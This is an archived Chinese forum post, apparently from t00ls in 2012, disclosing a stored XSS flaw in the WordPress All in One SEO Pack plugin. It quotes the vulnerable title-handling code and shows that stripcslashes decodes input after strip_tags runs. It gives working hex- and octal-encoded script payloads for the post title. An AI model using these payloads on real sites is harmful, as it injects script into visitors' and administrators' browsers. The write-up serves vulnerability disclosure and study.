@@ -1,0 +1,200 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>Wordpress Plugin[All-in-one-seo-pack] Xss</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>Wordpress Plugin[All-in-one-seo-pack] Xss</h1>
+
+<div class="meta">
+
+作者：jackal
+
+<br>
+
+发布时间：2012-12-29 17:16:22
+
+<br>
+
+浏览：3305
+
+&nbsp;&nbsp;
+
+评论：2
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">Wordpress Plugin[All-in-one-seo-pack] Xss</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2012-12-29 17:16:22</span>
+<span class="meta_comments"><a href="articles-21482.html#comments">2</a></span>
+                        <span class="meta_author"><a href="members-profile-191.html" title="jackal" rel="author" class="article-meta-data"><i class="fa fa-user"></i>jackal</a></span>
+                        <span class="meta_eyes">3305</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">前几天帮朋友更新下blog,顺便看下他的站安全,测试了下wordpress下的SEO插件.<br>
+<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwordpress.org%2Fextend%2Fplugins%2F" target="_blank">http://wordpress.org/extend/plugins/</a><br>
+Most Popular &gt;&gt;<br>
+All in One SEO Pack 1.6.15.3<br>
+Downloaded 13,210,199 times<br>
+<br>
+Seo插件允许你为每篇文章单独配置Title,Description,Keywords.<br>
+<br>
+aioseop.class.php<br>
+<br>
+后台主要提交Title,Description,Keywords<br>
+function wp_head()中过滤了Description和Keywords的双引号,没想到什么利用方法,主要看Title的利用.<div id="code0"><pre><code class="php">&lt;?php<br>
+function replace_title($content, $title) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; //去除HTML标签,以为安全了<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $title = trim(strip_tags($title));<br>
+&nbsp; &nbsp; &nbsp; &nbsp; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; $title_tag_start = "&lt;title&gt;";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $title_tag_end = "&lt;/title&gt;";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $len_start = strlen($title_tag_start);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $len_end = strlen($title_tag_end);<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; //这里转义出了问题<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $title = stripcslashes(trim($title));<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $start = strpos($content, $title_tag_start);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $end = strpos($content, $title_tag_end);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; $title_start = $start;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $title_end = $end;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $orig_title = $title;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; if ($start &amp;&amp; $end) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $header = substr($content, 0, $start + $len_start) . $title .&nbsp;&nbsp;substr($content, $end);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; } else {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; // this breaks some sitemap plugins (like wpg2)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; //$header = $content . "&lt;title&gt;$title&lt;/title&gt;";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $header = $content;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; return $header;<br>
+}<br>
+<br>
+$content = '&lt;html&gt;&lt;title&gt;mytitle&lt;/title&gt;&lt;body&gt;mybody&lt;/body&gt;&lt;/html&gt;';<br>
+$title&nbsp; &nbsp; &nbsp; &nbsp;&nbsp;&nbsp;= 'eviltitle';<br>
+$title&nbsp; &nbsp; &nbsp; &nbsp;&nbsp;&nbsp;= '&lt;del&gt;eviltitle&lt;/del&gt;';<br>
+$title&nbsp; &nbsp; &nbsp; &nbsp;&nbsp;&nbsp;= '\x3c/title&gt;\x3cscript&gt;alert("xss");\x3c/script&gt;';<br>
+$title&nbsp; &nbsp; &nbsp; &nbsp;&nbsp;&nbsp;= '\74/title&gt;\74script&gt;alert("xss");\74/script&gt;';<br>
+echo replace_title($content, $title);<br>
+?&gt;</code></pre></div><a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fphp.net%2Fmanual%2Fzh%2Ffunction.stripcslashes.php" target="_blank">http://php.net/manual/zh/function.stripcslashes.php</a><br>
+<br>
+返回反转义后的字符串。可识别类似 C 语言的 \n，\r，... 八进制以及十六进制的描述。 <br>
+<br>
+所以我们直接提交:<br>
+<br>
+\x3c/title&gt;\x3cscript&gt;alert("xss");\x3c/script&gt;<br>
+<br>
+\74/title&gt;\74script&gt;alert("xss");\74/script&gt;<br>
+<br>
+成功触发Xss,如图:<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1212/1212291715bd544ecd5ee2ac78.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1212/1212291715bd544ecd5ee2ac78.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1212/1212291715f36b11f734fc26c4.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1212/1212291715f36b11f734fc26c4.jpg" class="size-full visible animated" width="480px"></a></div><br>
+三个鸡肋的地方:<br>
+1.需要安装此插件,-_-||<br>
+2.至少需要文章提交者的权限.<br>
+3.后台管理员管理文章列表时可以直接看到这个构造的标题并htmlspecialchars输出,容易暴露.</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="../images/uc_server/images/noavatar_middle.gif" class="dzavatar"><div class="description"><a class="bio" href="members-profile-191.html"><span>jackal</span></a><span class="posts">6篇文章</span><span class="posts">62篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
